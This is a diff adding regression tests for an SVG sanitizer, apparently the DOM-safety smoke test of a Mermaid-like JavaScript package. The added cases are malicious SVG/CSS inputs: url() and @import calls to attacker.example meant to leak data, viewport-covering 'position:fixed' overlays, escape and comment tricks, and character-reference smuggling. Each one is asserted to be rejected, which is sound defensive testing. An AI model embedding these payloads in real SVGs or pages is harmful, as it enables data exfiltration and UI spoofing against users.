@@ -465,7 +465,14 @@ assert.doesNotThrow(() =>
   ),
 );
 assert.doesNotThrow(() =>
-  assertSelfContainedSvgForDom('<svg><style>text { fill: url(/* local */ #fill); }</style><text>ok</text></svg>'),
+  assertSelfContainedSvgForDom('<svg><style>text { fill: /* local */ url(#fill); }</style><text>ok</text></svg>'),
+);
+assert.doesNotThrow(() =>
+  assertSelfContainedSvgForDom('<svg><style>text { fill: url("#fill" /* local */); }</style><text>ok</text></svg>'),
+);
+assert.throws(
+  () => assertSelfContainedSvgForDom('<svg><style>text { fill: url(/* local */ #fill); }</style><text>ok</text></svg>'),
+  /malformed SVG CSS/,
 );
 assert.doesNotThrow(() => assertSelfContainedSvgForDom("<svg><style/></svg>"));
 for (const assertSvg of [assertSelfContainedSvgForDom, assertNavigableSvgForDom]) {
@@ -876,5 +883,81 @@ assert.throws(
   () => assertSelfContainedSvgForDom('<svg><animate attributeName="href" to="https://example.com/x"/></svg>'),
   /active/,
 );
+
+// CSS Syntax Level 3 bypass regressions (DA12-P0-001).
+for (const svg of [
+  '<svg><style>.a{content:"/*"}.b{background:url("https://attacker.example/leak")}</style></svg>',
+  "<svg><style>.a{content:'/*'}.b{background:url('https://attacker.example/leak')}</style></svg>",
+  String.raw`<svg><style>@layer \2f\2a;@import url("https://attacker.example/evil.css");</style></svg>`,
+  '<svg><style>.a{content:"url(#";background:url("https://attacker.example/leak")}</style></svg>',
+  '<svg><rect fill=\'"url(#" url("https://attacker.example/leak")\'/></svg>',
+  '<svg><style>.a{fill:url(#a/*);background:url("https://attacker.example/leak")}</style></svg>',
+  '<svg><style>.a{fill:url(https://attacker.example/leak/*)}</style></svg>',
+  '<svg><style>.a{fill:url(/*);background:url("https://attacker.example/leak");/* */#ok)}</style></svg>',
+  '<svg><style>.a{background:src("https://attacker.example/leak")}</style></svg>',
+  '<svg><style>.a{background:cross-fade(50% "https://attacker.example/leak", transparent)}</style></svg>',
+  '<svg><style>.a{background:element(#host)}</style></svg>',
+]) {
+  assert.throws(() => assertSelfContainedSvgForDom(svg), /CSS resource|CSS URL/);
+}
+for (const svg of [
+  '<svg><style>.a{content:"/*"}.b{position:fixed;inset:0}</style></svg>',
+  '<svg><style>.a{content:"}";position:fixed;inset:0;z-index:999999}</style></svg>',
+  '<svg><style>.a{.b{color:red}position:fixed;inset:0}</style></svg>',
+  '<svg><style>.a{&{position:fixed;inset:0}}</style></svg>',
+  String.raw`<svg><style>.a{p\6fsition:f\69xed}</style></svg>`,
+  '<svg><style>.a{position/*c*/:/*c*/fixed}</style></svg>',
+  '<svg><style>.a{--p:fixed;position:var(--p)}</style></svg>',
+  '<svg><style>svg{position:absolute}svg{inset:0}</style></svg>',
+  '<svg style="inset:0"><style>svg{position:absolute}</style></svg>',
+  '<svg><style>&#x2f;*;svg{position:fixed;inset:0}*&#x2f;</style></svg>',
+  '<svg><style>@function --p(){result:fixed}svg{position:--p();inset:0}</style></svg>',
+  '<svg><style>svg{position:-webkit-sticky;top:0}</style></svg>',
+  '<svg><style>svg{position:first-valid(fixed)}</style></svg>',
+]) {
+  assert.throws(() => assertSelfContainedSvgForDom(svg), /viewport-escaping CSS/);
+}
+for (const svg of [
+  '<svg><desc><style/>svg{position:fixed}/*</desc></svg>',
+  '<svg><foreignObject><div/></foreignObject><style/>svg{position:fixed}/*</svg>',
+]) {
+  assert.throws(() => assertSelfContainedSvgForDom(svg), /style must contain text only/);
+}
+for (const svg of [
+  '<svg><style>/*&ast;/svg{position:fixed}/*&ast;*/</style></svg>',
+  '<svg><text style="/*&ast;/position:fixed;/*&ast;*/">x</text></svg>',
+  '<svg><rect fill="/*&ast;/url(https://attacker.example/leak)/*&ast;*/"/></svg>',
+  '<svg><text style="&SOL;*;position:fixed;*&SOL;">x</text></svg>',
+  '<svg><text style="content:&APOS;;position:fixed;&APOS;">x</text></svg>',
+]) {
+  assert.throws(() => assertSelfContainedSvgForDom(svg), /character references|viewport-escaping CSS/);
+}
+assert.throws(
+  () => assertSelfContainedSvgForDom('<svg><image href="&#0;#ok" width="10" height="10"/></svg>'),
+  /external resource/,
+);
+for (const svg of [
+  '<svg><style>.a{content:"/*"}:host{color:red}</style></svg>',
+  '<svg><style>:/*c*/host{color:red}</style></svg>',
+  String.raw`<svg><style>::sl\6ftted(*){display:block}</style></svg>`,
+]) {
+  assert.throws(() => assertSelfContainedSvgForDom(svg), /shadow CSS/);
+}
+for (const svg of [
+  '<svg><style>/* unclosed comment</style></svg>',
+  '<svg><style>.a{content:"unclosed}</style></svg>',
+  '<svg><style>.a{content:"bad\nstring"}</style></svg>',
+  '<svg><style>.a{color:red</style></svg>',
+  '<svg><style>.a{fill:url("#ok" cross-origin(anonymous))}</style></svg>',
+]) {
+  assert.throws(() => assertSelfContainedSvgForDom(svg), /malformed SVG CSS/);
+}
+for (const svg of [
+  '<svg><style>/* comment */ .node { font-family: "trebuchet ms", verdana; fill: url(#arrowhead); content: "a}b"; --position: fixed; --inset: 0; } @keyframes dash { to { stroke-dashoffset: 0; } } @supports (position: fixed) { .node { fill: #fff; } }</style></svg>',
+  '<svg><style>.node { fill: url(#a/*); content: "url(#"; }</style></svg>',
+  '<svg><style>.node { content: "/*"; fill: #fff; } .other { stroke: #000; }</style></svg>',
+]) {
+  assert.doesNotThrow(() => assertSelfContainedSvgForDom(svg));
+}
 
 console.log("@mermanjs/web DOM safety smoke passed");
